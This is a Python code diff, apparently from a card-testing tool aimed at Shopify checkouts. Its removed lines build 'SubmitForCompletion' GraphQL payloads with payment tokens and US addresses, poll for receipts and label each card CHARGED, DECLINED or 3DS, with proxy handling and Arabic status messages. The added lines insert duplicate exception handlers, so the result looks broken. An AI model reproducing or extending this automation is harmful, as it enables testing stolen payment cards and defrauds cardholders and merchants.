+                        print(f"⚠️ Unknown Status - Manual check needed: {final_url}")
 
-                        data = gr.json()
-                        completion = data.get("data", {}).get("submitForCompletion", {})
-
-                        if completion.get("receipt"):
-                            receipt_id = completion["receipt"].get("id")
-
-                        if completion.get("errors"):
-                            codes = [e.get("code") for e in completion["errors"] if "code" in e]
-                            soft = {"TAX_NEW_TAX_MUST_BE_ACCEPTED", "WAITING_PENDING_TERMS"}
-                            non_soft = [c for c in codes if c not in soft]
-                            if non_soft:
-                                result["status"] = self._map_error(non_soft)
-                                result["message"] = ", ".join(non_soft)
-                                result["elapsed"] = int(time.time() - t0)
-                                return result
-                            if attempt == 0 and all(c in soft for c in codes):
-                                await asyncio.sleep(2)
-                                continue
-
-                        if completion.get("reason"):
-                            result["status"] = "DECLINED"
-                            result["message"] = completion["reason"]
-                            result["elapsed"] = int(time.time() - t0)
-                            return result
-
-                        if receipt_id:
-                            break
-                    except Exception as e:
-                        if attempt == 0:
-                            await asyncio.sleep(2)
-                            continue
-                        result["message"] = f"GraphQL: {type(e).__name__}"
-                        result["elapsed"] = int(time.time() - t0)
-                        return result
-
-                if not receipt_id:
-                    result["message"] = "لم يتم استلام receipt"
-                    result["elapsed"] = int(time.time() - t0)
-                    return result
-
-                # ─── 8) Polling ───
-                poll_payload = self._build_poll_payload(receipt_id, session_token)
-                for _ in range(10):
-                    await asyncio.sleep(3)
-                    try:
-                        pr = await session.post(graphql_url, headers=graphql_headers,
-                                                json=poll_payload)
-                        if pr.status_code != 200:
-                            continue
-                        receipt = pr.json().get("data", {}).get("receipt", {})
-                        typename = receipt.get("__typename", "")
-
-                        if typename == "ProcessedReceipt" or "orderIdentity" in receipt:
-                            result["status"] = "CHARGED"
-                            result["order"] = (receipt.get("orderIdentity") or {}).get("id", "N/A")
-                            result["message"] = "Payment Successful"
-                            result["elapsed"] = int(time.time() - t0)
-                            return result
-
-                        if typename == "ActionRequiredReceipt":
-                            result["status"] = "3DS"
-                            result["message"] = "3D Secure required"
-                            result["elapsed"] = int(time.time() - t0)
-                            return result
-
-                        if typename == "FailedReceipt":
-                            err = (receipt.get("processingError") or {}).get(
-                                "code", "DECLINED")
-                            result["status"] = "DECLINED"
-                            result["message"] = err
-                            result["elapsed"] = int(time.time() - t0)
-                            return result
-                    except Exception:
-                        continue
-
-                result["status"] = "UNKNOWN"
-                result["message"] = "انتهت المحاولات دون نتيجة"
-                result["elapsed"] = int(time.time() - t0)
-                return result
-
-        except httpx.TimeoutException:
-            result["message"] = "مهلة"
-        except httpx.ConnectError:
-            result["message"] = "فشل الاتصال"
-        except httpx.ProxyError:
-            result["message"] = "خطأ بروكسي"
         except Exception as e:
-            result["message"] = f"{type(e).__name__}: {str(e)[:80]}"
+            print(f"❌ An error occurred in main: {e}")
 
-        result["elapsed"] = int(time.time() - t0)
-        return result
+        except Exception as e:
+            print(f"❌ An error occurred in main: {e}")
 
-    def _map_error(self, codes):
-        codes = [c.upper() for c in codes]
-        for c in codes:
-            if "DECLIN" in c or "INSUFFICIENT" in c or "CARD" in c:
-                return "DECLINED"
-            if "3DS" in c or "AUTHENTICATION" in c:
-                return "3DS"
-        return "ERROR"
-
-    def _build_graphql_payload(self, session_token, queue_token, stable_id,
-                               payment_id, add1, city, state_short, zip_code,
-                               fname, lname, phone, email, variant_id, token,
-                               random_page_id, site_url, sessionid):
-        address = {
-            "streetAddress": {
-                "address1": add1, "address2": "", "city": city,
-                "countryCode": "US", "postalCode": zip_code, "company": "",
-                "firstName": fname, "lastName": lname,
-                "zoneCode": state_short, "phone": phone,
-            }
-        }
-        return {
-            "query": "mutation SubmitForCompletion($input:NegotiationInput!,$attemptToken:String!,$metafields:[MetafieldInput!],$postPurchaseInquiryResult:PostPurchaseInquiryResultCode,$analytics:AnalyticsInput){submitForCompletion(input:$input attemptToken:$attemptToken metafields:$metafields postPurchaseInquiryResult:$postPurchaseInquiryResult analytics:$analytics){...on SubmitSuccess{receipt{...ReceiptDetails __typename}__typename}...on SubmitAlreadyAccepted{receipt{...ReceiptDetails __typename}__typename}...on SubmitFailed{reason __typename}...on SubmitRejected{errors{...on NegotiationError{code localizedMessage __typename}__typename}__typename}...on Throttled{pollAfter pollUrl queueToken __typename}...on CheckpointDenied{redirectUrl __typename}...on SubmittedForCompletion{receipt{...ReceiptDetails __typename}__typename}__typename}}fragment ReceiptDetails on Receipt{...on ProcessedReceipt{id token __typename}...on ProcessingReceipt{id pollDelay __typename}...on ActionRequiredReceipt{id __typename}...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated __typename}__typename}__typename}__typename}",
-            "variables": {
-                "input": {
-                    "checkpointData": None,
-                    "sessionInput": {"sessionToken": session_token},
-                    "queueToken": queue_token,
-                    "discounts": {"lines": [], "acceptUnexpectedDiscounts": True},
-                    "delivery": {
-                        "deliveryLines": [{
-                            "selectedDeliveryStrategy": {
-                                "deliveryStrategyMatchingConditions": {
-                                    "estimatedTimeInTransit": {"any": True},
-                                    "shipments": {"any": True},
-                                },
-                                "options": {},
-                            },
-                            "targetMerchandiseLines": {"lines": [{"stableId": stable_id}]},
-                            "destination": address,
-                            "deliveryMethodTypes": ["SHIPPING"],
-                            "expectedTotalPrice": {"any": True},
-                            "destinationChanged": True,
-                        }],
-                        "noDeliveryRequired": [],
-                        "useProgressiveRates": False,
-                        "prefetchShippingRatesStrategy": None,
-                    },
-                    "merchandise": {
-                        "merchandiseLines": [{
-                            "stableId": stable_id,
-                            "merchandise": {
-                                "productVariantReference": {
-                                    "id": f"gid://shopify/ProductVariantMerchandise/{variant_id}",
-                                    "variantId": f"gid://shopify/ProductVariant/{variant_id}",
-                                    "properties": [],
-                                    "sellingPlanId": None,
-                                    "sellingPlanDigest": None,
-                                },
-                            },
-                            "quantity": {"items": {"value": 1}},
-                            "expectedTotalPrice": {"any": True},
-                            "lineComponentsSource": None,
-                            "lineComponents": [],
-                        }],
-                    },
-                    "payment": {
-                        "totalAmount": {"any": True},
-                        "paymentLines": [{
-                            "paymentMethod": {
-                                "directPaymentMethod": {
-                                    "paymentMethodIdentifier": payment_id,
-                                    "sessionId": sessionid,
-                                    "billingAddress": address,
-                                    "cardSource": None,
-                                },
-                            },
-                            "amount": {"any": True},
-                            "dueAt": None,
-                        }],
-                        "billingAddress": address,
-                    },
-                    "buyerIdentity": {
-                        "buyerIdentity": {
-                            "presentmentCurrency": "USD",
-                            "countryCode": "US",
-                        },
-                        "contactInfoV2": {
-                            "emailOrSms": {"value": email, "emailOrSmsChanged": False},
-                        },
-                        "marketingConsent": [{"email": {"value": email}}],
-                        "shopPayOptInPhone": {"countryCode": "US"},
-                    },
-                    "tip": {"tipLines": []},
-                    "taxes": {
-                        "proposedAllocations": None,
-                        "proposedTotalAmount": {"value": {"amount": "0", "currencyCode": "USD"}},
-                        "proposedTotalIncludedAmount": None,
-                        "proposedMixedStateTotalAmount": None,
-                        "proposedExemptions": [],
-                    },
-                    "note": {"message": None, "customAttributes": []},
-                    "localizationExtension": {"fields": []},
-                    "nonNegotiableTerms": None,
-                    "scriptFingerprint": {
-                        "signature": None, "signatureUuid": None,
-                        "lineItemScriptChanges": [], "paymentScriptChanges": [],
-                        "shippingScriptChanges": [],
-                    },
-                    "optionalDuties": {"buyerRefusesDuties": False},
-                },
-                "attemptToken": f"{token}-{random.random()}",
-                "metafields": [],
-                "analytics": {
-                    "requestUrl": f"{site_url}/checkouts/cn/{token}",
-                    "pageId": random_page_id,
-                },
-            },
-            "operationName": "SubmitForCompletion",
-        }
-
-    def _build_poll_payload(self, receipt_id, session_token):
-        return {
-            "query": "query PollForReceipt($receiptId:ID!,$sessionToken:String!){receipt(receiptId:$receiptId,sessionInput:{sessionToken:$sessionToken}){...ReceiptDetails __typename}}fragment ReceiptDetails on Receipt{...on ProcessedReceipt{id token redirectUrl orderIdentity{buyerIdentifier id __typename}__typename}...on ProcessingReceipt{id pollDelay __typename}...on ActionRequiredReceipt{id action{...on CompletePaymentChallenge{offsiteRedirect url __typename}__typename}__typename}...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated hasOffsitePaymentMethod __typename}__typename}__typename}__typename}",
-            "variables": {"receiptId": receipt_id, "sessionToken": session_token},
-            "operationName": "PollForReceipt",
-        }
+if __name__ == "__main__":
+    try:
+        asyncio.run(main())
+    except KeyboardInterrupt:
+        print("\nInterrupted by user, exiting.")
